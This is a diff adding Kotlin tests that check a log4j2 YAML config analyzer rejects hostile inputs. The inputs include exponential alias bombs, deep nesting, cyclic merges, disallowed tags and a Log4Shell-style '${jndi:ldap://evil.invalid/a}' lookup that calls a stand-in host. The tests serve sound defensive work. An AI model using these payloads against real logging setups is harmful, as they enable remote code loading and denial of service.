@@ -405,4 +405,67 @@ class LoggingAndObserveHardeningTest {
             )
         assertEquals("com.acme:sample" to "1.2.3", parsed)
     }
+
+    @Test
+    fun `LoggingStructuredConfigInspector blocks exponential YAML alias-DAG bombs quickly`(
+        @TempDir tmp: Path,
+    ) {
+        val dagBomb =
+            buildString {
+                appendLine("a0: &a0 { k: v }")
+                for (i in 1..25) {
+                    appendLine("a$i: &a$i [*a${i - 1}, *a${i - 1}]")
+                }
+            }
+        val jar = jarWithResources(tmp.resolve("log4j-dag.jar"), mapOf("log4j2.yml" to dagBomb))
+        val dagEx =
+            assertThrows(SbobFailureException::class.java) {
+                LoggingConfigAnalyzer.analyze(FatJarUniverse.open(jar))
+            }
+        assertEquals(ExitCode.ERR_INVALID_CONFIGURATION, dagEx.exitCode)
+
+        val tooDeep = "{a:".repeat(33) + "1" + "}".repeat(33)
+        val deepJar = jarWithResources(tmp.resolve("log4j-deep.jar"), mapOf("log4j2.yml" to tooDeep))
+        val ex =
+            assertThrows(SbobFailureException::class.java) {
+                LoggingConfigAnalyzer.analyze(FatJarUniverse.open(deepJar))
+            }
+        assertEquals(ExitCode.ERR_INVALID_CONFIGURATION, ex.exitCode)
+        assertFalse(ex.message.orEmpty().contains("\$LoggingConfigAnalyzer"))
+    }
+
+    @Test
+    fun `LoggingStructuredConfigInspector blocks cyclic merges disallowed tags and handles BOM YAML`(
+        @TempDir tmp: Path,
+    ) {
+        val rejected =
+            mapOf(
+                "cyclic-merge.yml" to "a: &a { !!merge <<: *a }\n",
+                "set-hidden.yml" to "Configuration:\n  Appenders: !!set\n    ? JMS\n    ? File\n",
+                "optional-jndi.yml" to "Configuration:\n  Properties: !!java.util.Optional\n    value: \"\${jndi:ldap://evil.invalid/a}\"\n",
+                "optional-jms.yml" to "Configuration:\n  Appenders: !!java.util.Optional\n    class: JmsAppender\n",
+                "deep-class.yml" to "{a:".repeat(32) + "{class: com.acme.MyAppender}" + "}".repeat(32),
+            )
+        for ((name, yaml) in rejected) {
+            val jar = jarWithResources(tmp.resolve("$name.jar"), mapOf("log4j2.yml" to yaml))
+            val ex =
+                assertThrows(SbobFailureException::class.java, {
+                    LoggingConfigAnalyzer.analyze(FatJarUniverse.open(jar))
+                }, "Expected ERR_INVALID_CONFIGURATION for $name")
+            assertEquals(ExitCode.ERR_INVALID_CONFIGURATION, ex.exitCode, "Wrong exit code for $name")
+        }
+
+        val bomYaml =
+            "\uFEFF" +
+                """
+                Configuration:
+                  Appenders:
+                    File:
+                      name: F
+                      fileName: app.log
+                """.trimIndent()
+        val bomJar = jarWithResources(tmp.resolve("bom-l4j.jar"), mapOf("log4j2.yml" to bomYaml))
+        val bomResult = LoggingConfigAnalyzer.analyze(FatJarUniverse.open(bomJar))
+        assertTrue(bomResult.usesFileAppender)
+    }
 }
